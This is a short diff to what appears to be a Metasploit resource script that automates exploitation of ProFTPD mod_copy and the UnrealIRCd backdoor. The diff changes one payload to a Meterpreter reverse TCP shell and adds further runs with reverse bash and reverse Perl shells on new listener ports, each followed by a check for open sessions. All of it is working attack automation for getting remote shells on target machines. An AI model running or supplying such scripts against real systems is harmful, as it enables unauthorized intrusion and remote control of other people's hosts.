@@ -15,7 +15,7 @@ use exploit/unix/ftp/proftpd_modcopy_exec
 set RPORT 21
 set SITEPATH /var/www/html
 set TARGETURI /
-set PAYLOAD php/reverse_php
+set PAYLOAD php/meterpreter/reverse_tcp
 run
 sleep 25
 sessions -l
@@ -29,6 +29,11 @@ setg LPORT 4445
 use exploit/unix/irc/unreal_ircd_3281_backdoor
 set RPORT 6697
 set PAYLOAD cmd/unix/reverse_bash
+run
+sleep 25
+sessions -l
+set PAYLOAD cmd/unix/reverse_perl
+set LPORT 4455
 run
 sleep 25
 sessions -l
